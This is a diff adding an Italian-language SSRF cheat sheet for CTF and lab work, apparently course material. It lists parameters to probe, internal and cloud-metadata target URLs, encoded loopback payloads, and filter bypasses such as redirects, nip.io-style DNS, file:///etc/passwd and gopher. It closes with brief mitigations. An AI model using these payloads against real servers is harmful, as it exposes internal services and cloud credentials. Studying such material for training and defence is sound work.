@@ -1,0 +1,130 @@
+================================================================================
+SSRF — GUIDA APPROFONDITA CON ESEMPI E BYPASS (CTF / LAB)
+Riferimento: WS_1.2 - File Disclosure and SSRF
+================================================================================
+Solo target autorizzati.
+================================================================================
+
+--------------------------------------------------------------------------------
+1) COSA STAI SFRUTTANDO
+--------------------------------------------------------------------------------
+
+Il backend compie una richiesta (HTTP, a volte altri schemi) verso un indirizzo
+che controlli in parte. Tu non parli direttamente con il servizio interno:
+parli col server vulnerabile che fa da "proxy involontario".
+
+
+--------------------------------------------------------------------------------
+2) PARAMETRI DA CERCARE IN GARA
+--------------------------------------------------------------------------------
+
+  url=   link=   fetch=   path=   dest=   webhook=   avatar=   import=
+  next=  redirect=   continue=   file=   api=   proxy=   load=   src=
+
+
+--------------------------------------------------------------------------------
+3) OBIETTIVI TIPICI
+--------------------------------------------------------------------------------
+
+  A) Servizi interni (solo rete privata):
+       http://127.0.0.1:8080/admin
+       http://localhost/flag
+
+  B) Metadati cloud (AWS/GCP/Azure — path dipende dal provider):
+       http://169.254.169.254/latest/meta-data/
+     Spesso filtrato: servono varianti (IPv6, redirect, DNS).
+
+  C) Port scanning "a basso impatto" via differenze di errore/tempo
+     (solo se regolamento lo consente — attenzione al volume richieste).
+
+
+--------------------------------------------------------------------------------
+4) ESEMPI DI PAYLOAD (HTTP)
+--------------------------------------------------------------------------------
+
+  http://127.0.0.1/
+  http://127.0.0.1:80/
+  http://127.0.0.1:6379/        (Redis — raramente risponde HTTP utile)
+  http://0.0.0.0/
+  http://[::1]/                 (IPv6 localhost)
+
+Rappresentazioni alternative di 127.0.0.1 (utili se "127" è bloccato):
+
+  http://2130706433/            (decimale intero — parser HTTP variabili)
+  http://0x7f000001/
+  http://127.1/
+  http://127.0.1/
+
+Blocchi su "localhost":
+
+  http://localtest.me/          (DNS pubblico che punta a 127.0.0.1)
+  http://spoofed.burpcollaborator.net/  (no: esempio generico — in CTF usano
+                                         domini forniti o nip.io / sslip.io)
+
+
+--------------------------------------------------------------------------------
+5) BYPASS FILTRI COMUNI NELLE CHALLENGE
+--------------------------------------------------------------------------------
+
+--- 5.1 Blocco stringa "127.0.0.1" o "localhost" ---
+
+  - Usa una delle rappresentazioni numeriche §4.
+  - Redirect 302: se puoi far puntare il server a un tuo URL che redirige a
+    http://127.0.0.1/... (dipende se il client segue redirect e quanti hop).
+  - DNS custom: dominio che risolve a 127.0.0.1 (se non c'è allowlist DNS).
+
+--- 5.2 Blocco "http" ---
+
+  - Prova https (se libreria lo consente).
+  - Prova schema file:// (quasi sempre disabilitato; in CTF raro ma possibile):
+      file:///etc/passwd
+  - gopher:// (vecchi client PHP curl — CTF avanzati; payload crafting).
+
+--- 5.3 Blocco caratteri "." o ":" ---
+
+  - Encoding URL doppio per passare WAF che decodifica una volta.
+  - @ trick storico in URL parser (attenzione: molti client moderni lo mitigano):
+      http://evil@127.0.0.1/
+    (significato dipende dal parser — prova solo se vedi parsing naive)
+
+--- 5.4 Allowlist di host che finisce con "ctf.example.com" ---
+
+  Attacchi tipo:
+      http://127.0.0.1.ctf.example.com
+    funzionano solo se il controllo è suffix matching fragile (DNS resolution
+    può comunque andare a IP sbagliato — dipende da come la libreria risolve).
+
+  Alternativa classica:
+      http://evil-subdomain-127.0.0.1.nip.io/
+    (verifica tool DNS usato dalla challenge)
+
+--- 5.5 Solo porta 80 consentita ---
+
+  A volte il blocco è sulla porta, non sull'host. Prova:
+    http://127.0.0.1:80/rebind
+  Oppure servizi interni proprio sulla 80.
+
+
+--------------------------------------------------------------------------------
+6) DIFFERENZE DI RISPOSTA (DIAGNOSTICA)
+--------------------------------------------------------------------------------
+
+Annota sempre:
+  - status code (200 vs 500 vs 404)
+  - lunghezza body
+  - messaggi "Connection refused" vs timeout
+
+In blind SSRF, a volte l'unico output è un errore diverso o un tempo maggiore.
+
+
+--------------------------------------------------------------------------------
+7) MITIGAZIONE
+--------------------------------------------------------------------------------
+
+  Allowlist di URL; no IP privati; disabilita redirect non fidati; segmentazione
+  rete; metadati cloud con IMDSv2 (contesto cloud reale).
+
+
+================================================================================
+FINE GUIDA
+================================================================================
